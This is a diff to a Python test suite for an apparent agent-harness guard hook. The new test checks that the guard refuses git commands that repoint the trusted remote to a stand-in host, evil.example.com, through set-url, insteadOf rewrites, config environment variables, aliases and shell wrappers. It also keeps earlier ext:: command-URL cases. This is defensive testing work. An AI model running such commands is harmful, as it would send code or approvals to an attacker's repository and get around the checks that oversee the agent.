@@ -1898,11 +1898,12 @@ class TestBasics(Project):
                          "export GIT_CONFIG_VALUE_3='{u}'"]:  # its key set by an earlier command
                 cmd = form.format(u=ext.format(v=verb))
                 self.assertTrue(git_config_reason(cmd), cmd)
-        shown = ["U=https://example.com/r.git git --config-env=remote.origin.url=U fetch origin",
-                 "U=https://example.com/r.git git --config-env remote.origin.pushurl=U push origin",
+        # remote `o`, not `origin`: the trunk's remote (origin when it tracks none) is T-069's to refuse
+        shown = ["U=https://example.com/r.git git --config-env=remote.o.url=U fetch o",
+                 "U=https://example.com/r.git git --config-env remote.o.pushurl=U push o",
                  "U=git@example.com:r.git U+=x git --config-env=submodule.s.url=U submodule update",
                  "U='ext::git status' git --config-env=remote.origin.url=U fetch origin",
-                 "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.origin.url GIT_CONFIG_VALUE_0=https://x/r.git git fetch origin",
+                 "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.o.url GIT_CONFIG_VALUE_0=https://x/r.git git fetch o",
                  "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.o.url GIT_CONFIG_VALUE_0=\"https://$HOST/r.git\" git fetch o",
                  "export GIT_CONFIG_VALUE_3=https://x/r.git", "git -c remote.o.url=\"https://$TOKEN@x/r.git\" fetch o",
                  "git config remote.origin.url \"ssh://$HOST/r.git\"", "git config remote.origin.url https://x/r.git",
@@ -1927,6 +1928,59 @@ class TestBasics(Project):
             self.assertIn("reads as a git config file", why or "", new)
         self.assertIsNone(self.guard("Edit", {"file_path": str(p), "old_string": "[core]",
                                               "new_string": "[remote \"x\"]\n\turl = https://example.com/r.git\n[core]"}))
+
+    def test_guard_refuses_repointing_the_trusted_remote(self):
+        """T-069: approvals verify against the trunk fetched from the [shared] remote (local mode: pulled
+        from the remote the trunk tracks, `origin` when it tracks none), so an agent's git command that
+        changes where that remote fetches from is refused with a plain https URL too, not only ext::.
+        Reads pass, as do other remotes; .ergon.toml in the trunk's checkout stays refused (T-346);
+        outside an ergon project the guard says nothing."""
+        from unittest import mock
+        from ergon import config as _cfg, gates
+        url = "https://evil.example.com/r.git"
+        refused = [f"git remote set-url origin {url}", "git remote rename origin x", f"git config remote.origin.url {url}",
+                   "git config url.https://evil.example.com/.insteadOf https://example.com/",
+                   "git -c url.https://evil.example.com/.insteadOf=https://example.com/ fetch origin",
+                   "git remote remove origin", "git remote rename x origin", f"git remote set-url --push origin {url}",
+                   "git config --unset remote.origin.url", f"git config --add remote.origin.pushurl {url}",
+                   "git config --global url.a.pushInsteadOf b", f"git config set remote.origin.url {url}",
+                   f"U={url} git --config-env=remote.origin.url=U fetch origin",
+                   f"GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.origin.url GIT_CONFIG_VALUE_0={url} git fetch origin",
+                   f"bash -c 'git remote set-url origin {url}'", f"git -c alias.x='remote set-url origin {url}' x",
+                   f"git remote set-url \"$R\" {url}", "git remote remove \"$O\"", "git remote rename \"$O\" x",
+                   "git config --remove-section remote.origin", f"git remote add origin {url}"]
+        for cmd in refused:
+            self.assertIn("repointed remote", self.guard("Bash", {"command": cmd}) or "", cmd)
+        passed = ["git remote -v", "git remote get-url origin", "git config --get remote.origin.url", "git config -l",
+                  "git config remote.origin.url", f"git remote add upstream {url}", f"git config remote.o.url {url}",
+                  "git fetch origin", "git commit -qm 'git remote set-url origin x'",
+                  f"git remote add \"$N\" {url}", "git remote rename o \"$N\""]  # a new name can't be an existing remote
+        for cmd in passed:
+            self.assertIsNone(self.guard("Bash", {"command": cmd}), cmd)
+        # the remote the trunk tracks is the trusted one, and the [shared] remote when it's a name
+        sh("git", "config", "branch.main.remote", "upstream", cwd=self.root)
+        self.assertIn("repointed remote", self.guard("Bash", {"command": f"git remote set-url upstream {url}"}) or "")
+        self.assertIsNone(self.guard("Bash", {"command": f"git remote set-url origin {url}"}))
+        _cfg.configure(str(self.root))
+        with mock.patch.object(_cfg, "SHARED", {"remote": "share", "branch": "ergon-state"}):
+            self.assertEqual(gates.trusted_remotes(), {"share", "upstream"})
+            self.assertTrue(gates.remote_url_reason(f"git config remote.share.url {url}"))
+        with mock.patch.object(_cfg, "SHARED", {"remote": "git@example.com:r.git", "branch": "ergon-state"}):
+            self.assertEqual(gates.trusted_remotes(), {"upstream"})
+        # regression (T-346): .ergon.toml in the trunk's checkout can't be edited, only read
+        toml = str(self.root / ".ergon.toml")
+        for tool, inp in (("Edit", {"file_path": toml, "old_string": "[", "new_string": "[x"}),
+                          ("Write", {"file_path": toml, "content": "x = 1\n"}),
+                          ("Bash", {"command": "sed -i '' s/main/x/ .ergon.toml"})):
+            self.assertIn("tracked in the trunk's checkout", self.guard(tool, inp) or "", tool)
+        self.assertIsNone(self.guard("Bash", {"command": "cat .ergon.toml"}))
+        self.assertNotIn("Read", gates.GUARD_TOOLS.split("|"))  # the plugin never sends a Read to this guard
+        # outside an ergon project the guard does nothing, as before
+        bare = Path(self.tmp.name) / "bare"
+        bare.mkdir()
+        event = json.dumps({"tool_name": "Bash", "tool_input": {"command": f"git remote set-url origin {url}"},
+                            "cwd": str(bare)})
+        self.assertEqual(sh(sys.executable, str(ERGON), "hook", "guard", cwd=bare, env=self.env, inp=event).stdout, "")
 
     def test_protocol_allow_keys_cannot_reenable_ext(self):
         """T-232: protocol.allow / protocol.ext.allow set to always, user or a value the text doesn't
@@ -2069,13 +2123,15 @@ class TestBasics(Project):
                  "git fetch origin \"$BRANCH\"", "git push origin \"$BRANCH\"", "git push -u origin \"HEAD:$B\"",
                  "git pull origin \"$B\"", "git fetch --depth \"$N\" origin", "git clone -b \"$B\" https://x/r.git",
                  "git clone \"git@$HOST:r.git\" d", "git ls-remote origin \"$REF\"", "git remote add \"$NAME\" https://x/r.git",
-                 "git remote rename o \"$NEW\"", "git remote remove \"$O\"", "git submodule add https://x/r.git \"$P\"",
+                 "git remote rename o \"$NEW\"", "git submodule add https://x/r.git \"$P\"",
                  "git submodule update --init \"$P\"", "git archive --format=tar \"$REV\"", "git fetch --all",
                  "git clone \"ssh://$HOST/r.git\"", "git log \"$U\"", "git checkout \"$U\"", "git request-pull \"$V\" origin",
                  "echo \"git fetch $U\"", "git commit -m 'git fetch \"$U\"'"]
         for cmd in shown:
             self.assertIsNone(git_config_reason(cmd), cmd)
             self.assertIsNone(self.guard("Bash", {"command": cmd}), cmd)
+        # no ext:: URL, but the remote it removes may be the trunk's: T-069 refuses it
+        self.assertIsNone(git_config_reason("git remote remove \"$O\""))
 
     def test_stop_hook_blocks_on_lint_failure(self):
         self.ergon("new", "task", "Fix it", "--tier", "haiku")
